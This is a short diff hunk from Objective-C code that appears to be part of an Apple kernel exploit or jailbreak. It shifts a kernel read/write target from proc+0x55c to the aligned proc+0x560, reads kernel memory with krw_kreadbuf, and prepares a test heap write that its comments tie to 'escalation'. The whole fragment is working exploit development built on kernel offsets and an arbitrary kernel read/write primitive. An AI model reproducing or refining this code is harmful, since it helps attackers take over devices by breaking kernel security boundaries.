@@ -1686,16 +1686,15 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     // If this works, heap writes are unlocked and escalation is possible.
     BOOL heapWriteOK = NO;
     if (p && [self chainLooksLikeKernelPointer:p]) {
-        uint64_t commAddr = p + 0x55c;
-        char origComm[8];
-        memset(origComm, 0, sizeof(origComm));
-        krw_kreadbuf(commAddr, origComm, sizeof(origComm));
+        // v77b: proc+0x55c is NOT 8-byte aligned (0x55c & 7 = 4).
+        // Use proc+0x560 instead — still inside comm ("inus\0..."), aligned.
+        uint64_t commAddr = p + 0x560;
         uint64_t origVal = 0;
-        memcpy(&origVal, origComm, sizeof(origVal));
+        krw_kreadbuf(commAddr, &origVal, sizeof(origVal));
 
         const uint64_t heapPattern = UINT64_C(0xDEADF2B04EA17E57);
         [self append:[NSString stringWithFormat:
-            @"B1b HEAP_TEST addr=%#llx (proc+0x55c) orig=%#llx", commAddr, origVal]];
+            @"B1b HEAP_TEST addr=%#llx (proc+0x560) orig=%#llx", commAddr, origVal]];
         // Flush before heap write — if F2-B panics like max did in v36,
         // the system log survives and we know exactly what was attempted.
         NSLog(@"B1b HEAP_WRITE ABOUT TO FIRE addr=%#llx pattern=%#llx orig=%#llx",
